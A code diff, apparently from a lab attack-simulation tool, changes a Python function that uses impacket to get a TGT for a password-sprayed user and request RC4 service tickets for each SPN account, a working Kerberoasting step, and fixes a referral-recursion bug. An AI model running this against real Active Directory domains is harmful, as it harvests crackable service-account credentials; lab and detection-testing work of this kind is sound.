@@ -59,7 +59,7 @@ def find_spns(cfg: LabConfig, user: str, password: str) -> list[tuple[str, str]]
 
 
 def request_tickets(cfg: LabConfig, user: str, password: str, spns: list[tuple[str, str]]) -> int:
-    """TGT for the sprayed user, then one service ticket per SPN account. impacket asks for RC4 (0x17) first."""
+    """TGT for the sprayed user, then one service ticket per SPN (RC4 requested first, 0x17)."""
     from impacket.krb5 import constants
     from impacket.krb5.kerberosv5 import getKerberosTGS, getKerberosTGT
     from impacket.krb5.types import Principal
@@ -69,14 +69,16 @@ def request_tickets(cfg: LabConfig, user: str, password: str, spns: list[tuple[s
     kdc = check_target(cfg.dc_ip)
     tgt, cipher, _, session_key = getKerberosTGT(client, password, realm, "", "", kdcHost=kdc)
     count = 0
-    for account in sorted({a for a, _ in spns}):
-        # NT_MS_PRINCIPAL with a down-level logon name (DOMAIN\account), exactly as impacket's own
-        # GetUserSPNs.py builds it. A plain NT_ENTERPRISE principal makes the KDC return a referral whose
-        # sname never equals ours, and getKerberosTGS() then recurses on that referral forever.
-        server = Principal()
-        server.type = constants.PrincipalNameType.NT_MS_PRINCIPAL.value
-        server.components = [f"{cfg.netbios}\\{account}"]
-        getKerberosTGS(server, realm, cfg.dc_ip, tgt, cipher, session_key)
+    # Request each service ticket by its SPN string (NT_SRV_INST), not by the account name. On a KDC that
+    # canonicalises, a down-level account principal comes back named as the real SPN, so getKerberosTGS()'s
+    # sname-equality check never matches and it recurses on the "referral" forever (RecursionError). Asking
+    # for the SPN directly makes the returned sname equal what we sent, so it returns on the first reply.
+    # krbtgt is skipped: its ticket is sealed with the krbtgt key and is not a Kerberoasting target.
+    for account, spn in spns:
+        if account.lower() == "krbtgt":
+            continue
+        server = Principal(spn, type=constants.PrincipalNameType.NT_SRV_INST.value)
+        getKerberosTGS(server, realm, kdc, tgt, cipher, session_key)
         count += 1
         time.sleep(0.5)
     return count
